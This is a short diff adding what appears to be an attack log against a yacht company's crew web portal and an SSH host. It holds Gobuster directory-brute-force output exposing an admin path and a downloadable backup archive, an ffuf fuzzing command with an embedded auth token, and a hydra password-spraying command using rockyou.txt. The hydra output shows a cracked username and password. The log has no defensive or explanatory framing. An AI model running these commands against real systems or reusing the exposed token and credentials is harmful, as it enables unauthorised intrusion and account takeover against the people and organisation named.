@@ -1,0 +1,7 @@
+Gobuster v3.6
+[+] Url: https://crew.quillmereyachts.com/
+/admin (Status: 302) [--> https://sso.quillmereyachts.com/login]
+/backup-quillmere.zip (Status: 200)
+INFO ffuf -u https://crew.quillmereyachts.com/FUZZ -H "X-Auth: qmk_7Tz9LwPd3RbN5xVc"
+hydra -l lvandermeer -P rockyou.txt 192.0.2.33 ssh
+[22][ssh] host: 192.0.2.33   login: lvandermeer   password: seabreeze
